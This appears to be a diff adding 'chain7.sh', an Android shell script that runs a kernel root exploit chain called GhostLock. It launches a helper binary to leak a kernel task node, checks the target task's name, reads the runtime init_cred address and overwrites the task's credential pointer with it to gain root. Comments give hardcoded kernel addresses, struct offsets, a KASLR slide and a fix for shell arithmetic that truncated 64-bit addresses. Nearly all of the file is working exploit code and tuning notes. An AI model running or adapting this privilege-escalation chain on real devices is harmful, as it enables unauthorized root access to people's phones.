@@ -1,0 +1,107 @@
+#!/system/bin/sh
+# chain7.sh — GhostLock root chain v7 (device side, ONE adb shell).
+# Usage: chain7.sh <tag>   (tag = unique per attempt, e.g. a1t1)
+#
+# ROOT-CAUSE FIX (device owner 519b5d78, 20261128 08:10): /system/bin/sh on
+# Android is mksh and its $(( )) is 32-BIT SIGNED arithmetic. Every chain
+# script that computed a 64-bit kernel address on-device (node +/- delta)
+# TRUNCATED it to the low 32 bits and the erase then wrote to unmapped low
+# memory -> deterministic panic at the check/swap staging. Proof:
+# dumps/chain6-att1/c6_a1t1.marks — node=0xffffffe157fed288 (full width,
+# leak fine) but "swap L=0x57fed3c0" (truncated). This explains all 8
+# chain5/chain6 panics tonight AND every historical scripted failure
+# (auto_root/chain4 "no result" rounds); the morning 4x successes were
+# manual full-width commands.
+# FIX: ZERO shell arithmetic — every 64-bit operand is grep'd verbatim from
+# the tool's own full-width log lines:
+#   comm-check target  <- the keeper's "VERIFY comm: --wptr <0x...>" hint
+#   swap target        <- the keeper's "[target] ... real_cred=<0x...>" line
+#                         (= task+0x640, full width, exactly the swap target)
+#   init_cred          <- the credread staging's own gadget payload string
+# (static init_cred+slide was verified EQUAL to the runtime payload:
+#  0xffffff8009e0bfb8 + slide 0xe30200000 = 0xffffff8e3a00bfb8 — the
+#  constant was never wrong; only the shell arithmetic was.)
+NS=y7sf
+D=/data/local/tmp
+TAG=${1:-x}
+cd $D || exit 1
+mark() { echo "$(date +%H:%M:%S) [$TAG] $*" >> $D/c7_$TAG.marks; sync; }
+
+mark "chain7 start"
+setprop debug.$NS.cmd -
+setprop debug.$NS.meta -
+setprop debug.$NS.daemon -
+
+# 1) keeper: *(boot_id .data) = &init_task.tasks.prev  ->  tasks.tail node
+#    (morning-proven leak; addresses are literals, no arithmetic involved)
+nohup ./g4y7s_w32 --keeper --uid0 --ns $NS --act --fork-after 1200 \
+      --wptr 0xffffff8009dfc250 0xffffff8009eaa630 --log $D/c7_$TAG.keep.log \
+      >/dev/null 2>&1 &
+mark "keeper launched"
+# fork-free quiet period: covers the keeper staging window (~15-45 s); any
+# task created between the act-thread spawn and its gadget read (120 ms)
+# displaces the tasks.tail leak.
+sleep 55
+node=
+i=0
+while [ $i -lt 15 ]; do
+    node=$(grep -o 'node=0x[0-9a-f]*' c7_$TAG.keep.log 2>/dev/null | tail -1 | cut -d= -f2)
+    [ -n "$node" ] && break
+    sleep 3
+    i=$((i + 1))
+done
+mark "node=$node"
+[ -z "$node" ] && { echo "FAIL no-node"; exit 2; }
+
+# 2) comm self-check (briefing countermeasure b, restored): read the tail
+#    task's comm; it must decode as "y7s..." (y7sact / y7s<pid> — both are
+#    this keeper's pollers and either being rooted starts the daemon). A
+#    foreign tail (adb task, kernel thread) -> clean abort, no cred write.
+#    The target address comes FULL-WIDTH from the keeper's own VERIFY hint.
+VC=$(grep -o 'VERIFY comm: --wptr 0x[0-9a-f]*' c7_$TAG.keep.log | tail -1 | grep -o '0x[0-9a-f]*$')
+mark "commcheck addr=$VC"
+case "$VC" in
+0xffffff*) ;;
+*) echo "FAIL no-verify-hint $VC"; exit 7;;
+esac
+./g4y7s_w32 --wptr $VC 0xffffff8009eaa630 --rawx --log $D/c7_$TAG.chk.log \
+      > $D/c7_$TAG.chk.out 2>&1
+pay=$(grep -o 'payload=0x[0-9a-f]*' c7_$TAG.chk.out | tail -1 | cut -d= -f2)
+mark "comm payload=$pay"
+case "$pay" in
+*733779) mark "COMM_OK";;
+*) echo "FAIL comm $pay"; exit 3;;
+esac
+
+# 3) runtime init_cred read (morning-proven step 2): boot_id .data points at
+#    &init_task.real_cred; the staging prints its own gadget payload
+#    (stderr unbuffered). Collateral: init_task.cred(+0x648)=boot_id slot
+#    (morning-tolerated).
+./g4y7s_w32 --wptr 0xffffff8009dfc380 0xffffff8009eaa630 --log $D/c7_$TAG.cred.log \
+      > $D/c7_$TAG.cred.out 2>&1
+cred=$(grep -o 'payload=0x[0-9a-f]*' c7_$TAG.cred.out | tail -1 | cut -d= -f2)
+mark "credread payload=$cred"
+case "$cred" in
+0xffffff*) ;;
+*) echo "FAIL credread $cred"; exit 5;;
+esac
+
+# 4) swap: *(task+0x640) = <runtime init_cred>, both --raw. L is grep'd from
+#    the keeper's [target] line (full width; the tool labels it real_cred —
+#    on this vendor kernel +0x640 is the cred that flips getuid, the tool's
+#    own +0x800 label is wrong — G4-ROOT-ROUTE §3). Collateral:
+#    init_cred+8 (gid) = target (morning-proven harmless).
+L=$(grep -o 'real_cred=0x[0-9a-f]*' c7_$TAG.keep.log | tail -1 | cut -d= -f2)
+mark "swap L=$L X=$cred"
+case "$L" in
+0xffffff*) ;;
+*) echo "FAIL no-L $L"; exit 6;;
+esac
+./g4y7s_w32 --wptr $cred $L --raw --log $D/c7_$TAG.swap.log > $D/c7_$TAG.swap.out 2>&1
+mark "swap fired"
+sleep 6
+d=$(getprop debug.$NS.daemon)
+mark "daemon=$d"
+[ "$d" != "i7rootd" ] && { echo "FAIL no-daemon d=$d"; exit 4; }
+echo "ROOTED"
+mark "ROOTED"
